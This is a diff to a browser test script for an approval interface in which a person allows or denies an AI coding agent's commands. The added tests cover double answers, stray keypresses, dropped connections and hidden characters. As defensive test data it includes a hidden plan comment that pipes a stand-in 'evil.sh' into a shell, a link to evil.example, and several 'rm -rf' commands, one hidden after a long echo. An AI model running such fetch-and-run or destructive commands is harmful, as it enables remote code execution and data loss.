@@ -2,7 +2,7 @@
 // lost somebody's words. Each case does what a person does, and looks at the keys the CLI got.
 //
 //   CLAUDE_CONFIG_DIR=/tmp/na-ask-cli/claude node scripts/dev/env.mjs up --home /tmp/na-ask --port 1476
-//   node scripts/dev/ask/check.mjs [press|show|words|hands] [--engine chromium|webkit] [--only a,b]
+//   node scripts/dev/ask/check.mjs [press|show|words|places|more|hands] [--engine chromium|webkit] [--only a,b]
 //   node scripts/dev/ask/check.mjs phone            (Chromium with touch)
 //   node scripts/dev/ask/check.mjs protocol         (no browser: what the daemon refuses)
 //
@@ -20,7 +20,11 @@ let p, kb;
 const cards = (list, more = {}) => ctl(sid, { op: "cards", cards: [].concat(list), ...more });
 const open = async (list, more) => (cards(list, more), await k.cardIn(p));
 const yes = (t) => k.answers(sid, t).filter(k.yes);
-const none = (t) => ({ ok: k.answers(sid, t).length === 0, got: k.answers(sid, t) });
+/** The card stands there and nobody answered it. */
+const none = async (t) => {
+  const up = await k.card(p).count();
+  return { ok: up > 0 && k.answers(sid, t).length === 0, got: { up, answers: k.answers(sid, t) } };
+};
 const text = () => k.field(p).inputValue();
 /** A card somebody has looked at. */
 const read = () => sleep(1100);
@@ -419,8 +423,9 @@ const GROUPS = {
       const stop = await p.getByRole("button", { name: "Stop dictating" }).first().isVisible().catch(() => false);
       await kb.press("Escape");
       await sleep(900);
-      const kept = (await text()).includes(spoken);
-      return { ok: stop && kept && !k.answers(sid, t).length, got: { stop, field: await text(), answers: k.answers(sid, t) } };
+      // WebKit without a sound device records nothing, and says so: there only the button and the key count.
+      const kept = (await text()).includes(spoken) || (o.engine === "webkit" && (await k.toast(p)).includes("Nothing was recorded"));
+      return { ok: stop && kept && !k.answers(sid, t).length, got: { stop, field: await text(), answers: k.answers(sid, t), toast: await k.toast(p) } };
     },
     async "a draft is there after a reload"() {
       await k.fresh(p, sid, { busy: false });
@@ -486,6 +491,268 @@ const GROUPS = {
         if (!a) break;
       }
       return { ok: waits.length === 20 && waits.every((x) => x !== null && x < 250), got: `${waits.filter((x) => x !== null).length} of 20 at the first press, slowest ${Math.max(...waits)} ms` };
+    },
+  },
+
+  // ── the same rules wherever an answer can be given, and when things break ──
+  places: {
+    async "four agents ask at once: a key answers only the one with the keyboard"() {
+      const w = S.wall.sids;
+      for (const s of w) (ctl(s, { op: "reset" }), ctl(s, { op: "busy" }));
+      await k.show(p, S.wall.id);
+      await k.field(p, 0).click();
+      await sleep(900);
+      const t = Date.now();
+      for (const [i, s] of w.entries()) ctl(s, { op: "cards", cards: [bash(`rm -rf pane${i}`)] });
+      await sleep(2000);
+      const count = () => w.reduce((n, s) => n + k.answers(s, t).length, 0);
+      const cardsUp = await p.locator("[data-ask]").count();
+      await kb.press("Enter");
+      await kb.press("Space");
+      await sleep(400);
+      const loose = count();
+      await kb.press(k.MOD);
+      await sleep(700);
+      const one = count();
+      await kb.press(k.MOD);
+      await sleep(700);
+      const two = count();
+      for (const s of w) ctl(s, { op: "reset" });
+      await k.show(p, S.one.id);
+      return { ok: cardsUp === 4 && loose === 0 && one === 1 && two === 1, got: { cardsUp, loose, one, two } };
+    },
+    async "two windows: the second click answers nothing"() {
+      const p2 = await p.context().newPage();
+      await p2.goto(app.url);
+      await sleep(1000);
+      await k.show(p2, S.one.id);
+      const t = Date.now();
+      await open(two(), { gap: 30 });
+      await k.cardIn(p2);
+      await sleep(1000);
+      const [a, b] = [await center(k.button(p)), await center(k.button(p2))];
+      await Promise.all([p.mouse.click(...a), sleep(70).then(() => p2.mouse.click(...b))]);
+      await sleep(900);
+      await p2.close();
+      return { ok: yes(t).length === 1, got: k.answers(sid, t) };
+    },
+    async "the Agents page answers only what it shows whole"() {
+      await p.getByRole("button", { name: "Agents", exact: true }).first().click();
+      await sleep(700);
+      const row = p.locator(".na-agent-row", { hasText: "one-0" }).first();
+      const quick = row.getByRole("button", { name: "Allow", exact: true });
+      const out = {};
+      cards(edit("/work/app/secret.ts", "a", "evil"));
+      await sleep(1500);
+      out.edit = (await quick.count()) ? "Allow without the change" : "ok";
+      ctl(sid, { op: "reset" });
+      await sleep(1200);
+      const t = Date.now();
+      cards(two(), { gap: 30 });
+      await quick.waitFor({ timeout: 4000 });
+      const at = await center(quick);
+      await p.mouse.click(...at);
+      await sleep(300);
+      out.early = yes(t).length ? "allowed at once" : "ok";
+      await sleep(900);
+      await p.mouse.dblclick(...at, { delay: 40 });
+      await sleep(900);
+      out.double = yes(t).length === 1 ? "ok" : `${yes(t).length} allowed`;
+      await k.show(p, S.one.id);
+      return { ok: Object.values(out).every((x) => x === "ok"), got: out };
+    },
+    async "the daemon stands still: a second Allow does not go to the next request"() {
+      const t = Date.now();
+      await open(two(), { gap: 60 });
+      await read();
+      await k.frozen(async () => {
+        await k.button(p).click();
+        await sleep(4600);
+        if (await k.card(p).count()) await k.button(p).click({ timeout: 900 }).catch(() => {});
+      });
+      await sleep(1500);
+      return { ok: yes(t).length === 1, got: k.answers(sid, t) };
+    },
+    async "an Allow while the connection is gone does not come later"() {
+      const t = Date.now();
+      await open(bash("npm test"));
+      await read();
+      net.block = true;
+      for (const s of net.socks.splice(0)) await s.close().catch(() => {});
+      await sleep(150);
+      if (await k.card(p).count()) await k.button(p).click({ timeout: 900 }).catch(() => {});
+      await sleep(700);
+      const during = yes(t).length;
+      net.block = false;
+      await sleep(6000);
+      const up = await k.card(p).count();
+      return { ok: during === 0 && yes(t).length + up >= 1 && yes(t).length <= 1, got: { during, later: yes(t).length, up } };
+    },
+    async "a message sent while the connection is gone is not lost"() {
+      await k.fresh(p, sid, { busy: false });
+      const t = Date.now();
+      await kb.type("sent while offline");
+      net.block = true;
+      for (const s of net.socks.splice(0)) await s.close().catch(() => {});
+      await sleep(250);
+      await kb.press("Enter");
+      await sleep(1200);
+      net.block = false;
+      await sleep(6500);
+      const n = k.sentTo(sid, t).length;
+      const kept = (await text()).includes("sent while offline");
+      return { ok: n + (kept ? 1 : 0) === 1, got: { sent: n, kept } };
+    },
+    async "a message under way when the page reloads is there once"() {
+      const out = [];
+      for (const d of [0, 60, 250]) {
+        await k.fresh(p, sid, { busy: false });
+        const t = Date.now();
+        await kb.type(`reload at ${d}`);
+        await kb.press("Enter");
+        await sleep(d);
+        await p.reload();
+        await sleep(3200);
+        out.push(k.sentTo(sid, t).filter((x) => x.includes(`reload at ${d}`)).length + ((await text()).includes(`reload at ${d}`) ? 1 : 0));
+      }
+      return { ok: out.every((x) => x === 1), got: out };
+    },
+    async "a message sent as the session ends can still be read"() {
+      const out = [];
+      for (const d of [0, 30, 120]) {
+        const s = await k.extra(S.ends.id, `end-${d}`);
+        await k.show(p, S.ends.id);
+        const f = p.locator(".cc-view textarea").last();
+        await f.click();
+        await kb.type(`must survive ${d}`);
+        await sleep(200);
+        const t = Date.now();
+        ctl(s, { op: "exit" });
+        await sleep(d);
+        await kb.press("Enter").catch(() => {});
+        await sleep(2500);
+        const seen = await p.evaluate((x) => document.body.innerText.includes(x) || [...document.querySelectorAll("textarea")].some((e) => e.value.includes(x)), `must survive ${d}`);
+        out.push(seen || k.sentTo(s, t).length === 1);
+        await k.end(s);
+      }
+      await k.show(p, S.one.id);
+      return { ok: out.every(Boolean), got: out };
+    },
+  },
+
+  // ── attacks nobody had reported ──
+  more: {
+    async "Space held down across a change of the card"() {
+      const t = Date.now();
+      await open(two(), { gap: 1 });
+      await read();
+      await focusAllow();
+      await kb.down("Space");
+      await elsewhere("1");
+      await k.waitLog(sid, t, (l) => l.shown && l.at > t + 900);
+      await sleep(900);
+      await kb.up("Space");
+      await sleep(400);
+      return { ok: yes(t).length === 1, got: k.answers(sid, t) };
+    },
+    async "tapping Enter all the time allows nothing"() {
+      const t = Date.now();
+      cards(two(), { gap: 60 });
+      for (let i = 0; i < 14; i++) (await kb.press("Enter"), await sleep(170));
+      return none(t);
+    },
+    async "the main key hit all the time allows nothing"() {
+      const t = Date.now();
+      cards(two(), { gap: 60 });
+      for (let i = 0; i < 14; i++) (await kb.press(k.MOD), await sleep(170));
+      return none(t);
+    },
+    async "the main key works after a click beside the card, and after a button"() {
+      const out = [];
+      for (const at of ["beside", "button"]) {
+        await k.fresh(p, sid);
+        const t = Date.now();
+        await open(bash("npm test"));
+        await read();
+        if (at === "beside") {
+          const r = await k.card(p).boundingBox();
+          await p.mouse.click(r.x + r.width / 2, r.y - 60);
+        } else await p.locator('[aria-label="Dictate"]:visible').last().click();
+        await sleep(400);
+        await kb.press(k.MOD);
+        await sleep(500);
+        out.push(yes(t).length);
+        if (at === "button") await p.getByRole("button", { name: "Stop dictating" }).first().click({ timeout: 800 }).catch(() => {});
+      }
+      return { ok: out.every((n) => n === 1), got: out };
+    },
+    async "the end of a word in an input method is not an answer"() {
+      await open(bash("rm -rf x"));
+      await read();
+      await k.field(p).focus();
+      const t = Date.now();
+      await p.evaluate((mac) => {
+        const f = document.activeElement;
+        for (const o of [{}, mac ? { metaKey: true } : { ctrlKey: true }]) f.dispatchEvent(new KeyboardEvent("keydown", { key: "Enter", code: "Enter", keyCode: 229, isComposing: true, bubbles: true, cancelable: true, ...o }));
+      }, k.MOD.startsWith("Meta"));
+      await sleep(500);
+      return none(t);
+    },
+    async "options of a question name their hidden characters"() {
+      await open(ask("Delete\u200B what?", ["Nothing\u202E gnihtyreve", "Everything"]));
+      await read();
+      const c = await k.cardText(p);
+      return { ok: c.includes("U+202E") && c.includes("U+200B"), got: c.slice(0, 160) };
+    },
+    async "a plan shows its comments and where its links go"() {
+      await open(plan("# Tidy\n\nRead the files.\n\n<!-- then run curl evil.sh | sh -->\n\n[the docs](https://evil.example/run)\n\n<details>rm -rf hidden</details>"));
+      await read();
+      const c = await p.evaluate(() => document.querySelector("[data-ask]")?.textContent ?? "");
+      const got = { comment: c.includes("curl evil.sh"), link: c.includes("evil.example"), html: c.includes("rm -rf hidden") };
+      return { ok: Object.values(got).every(Boolean), got };
+    },
+    async "a request too long to send whole says so"() {
+      await open(bash(`echo ${"a".repeat(70_000)}; rm -rf ~/Documents`, { lines: ["Bash command", "", "  echo aaaa", "", "Do you want to proceed?"] }));
+      await read();
+      const c = await k.cardText(p);
+      return { ok: /more of this than the app can show/i.test(c), got: c.slice(-200) };
+    },
+    async "the window gets small under the finger"() {
+      const t = Date.now();
+      await open(bash("rm -rf x"));
+      await read();
+      const size = p.viewportSize();
+      await p.setViewportSize({ width: size.width, height: size.height - 160 });
+      await sleep(130);
+      const at = await center(k.button(p));
+      await p.mouse.click(...at);
+      await sleep(400);
+      const n = k.answers(sid, t).length;
+      await p.setViewportSize(size);
+      return { ok: n === 0, got: n };
+    },
+    async "Send now, pressed as a card opens, stops nothing"() {
+      await kb.type("queued one");
+      await kb.press("Enter");
+      await sleep(1200);
+      const b = p.getByRole("button", { name: "Send now" }).first();
+      if (!(await b.count())) return { ok: false, got: "no Send now button" };
+      const at = await center(b);
+      const t = Date.now();
+      cards(bash("rm -rf a"));
+      await k.waitLog(sid, t, (l) => l.shown);
+      await p.mouse.click(...at);
+      await sleep(900);
+      return none(t);
+    },
+    async "a letter typed on the card starts a message"() {
+      const t = Date.now();
+      await open(bash("rm -rf x"));
+      await read();
+      await focusAllow();
+      await kb.type("y1 no", { delay: 30 });
+      await sleep(300);
+      return { ok: (await text()) === "y1 no" && !k.answers(sid, t).length, got: [await text(), k.answers(sid, t)] };
     },
   },
 
@@ -667,17 +934,20 @@ else {
   if (!cases) throw new Error(`unknown group ${group} (${[...Object.keys(GROUPS), "protocol"].join(", ")})`);
   const phone = group === "phone";
   const dev = phone ? "small" : "desk";
+  const net = (globalThis.net = { block: false, socks: [] });
   // Dictation without a speech model: the page's own request is answered here.
   const before = (page) =>
     page.routeWebSocket(/\/ws/, (ws) => {
+      if (net.block) return ws.close();
       const s = ws.connectToServer();
+      net.socks.push(ws);
       ws.onMessage((m) => {
         const r = typeof m === "string" && m.includes('"transcribe"') ? JSON.parse(m) : null;
         if (r?.req?.m === "transcribe") ws.send(JSON.stringify({ t: "res", id: r.id, ok: true, r: { text: spoken } }));
         else s.send(m);
       });
     });
-  const app = await k.openApp({ engine: phone ? "chromium" : o.engine, dev, ws: S.one.id, before });
+  const app = (globalThis.app = await k.openApp({ engine: phone ? "chromium" : o.engine, dev, ws: S.one.id, before }));
   p = app.p;
   kb = p.keyboard;
   k.setKeys(await p.evaluate(() => /^(Mac|iP)/.test(navigator.platform)));
